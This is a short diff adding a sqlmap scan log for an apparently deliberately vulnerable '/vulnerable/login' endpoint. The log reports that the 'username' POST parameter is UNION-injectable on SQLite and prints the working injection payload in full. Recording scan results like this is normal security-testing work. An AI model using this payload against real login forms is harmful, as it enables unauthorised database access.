@@ -1,0 +1,8 @@
+=== sqlmap: /vulnerable/login (parametr username) ===
+[18:11:19] [WARNING] heuristic (basic) test shows that POST parameter 'username' might not be injectable
+[18:11:22] [INFO] POST parameter 'username' is 'Generic UNION query (NULL) - 1 to 10 columns' injectable
+POST parameter 'username' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: username=-7832' UNION ALL SELECT NULL,NULL,NULL,CONCAT(CONCAT('qqvjq','mkrdEJQycxSeiOLpBPAXmcVrdoghFAuDrWhuxVNL'),'qzppq')-- Cnlw&password=admin
+back-end DBMS: SQLite
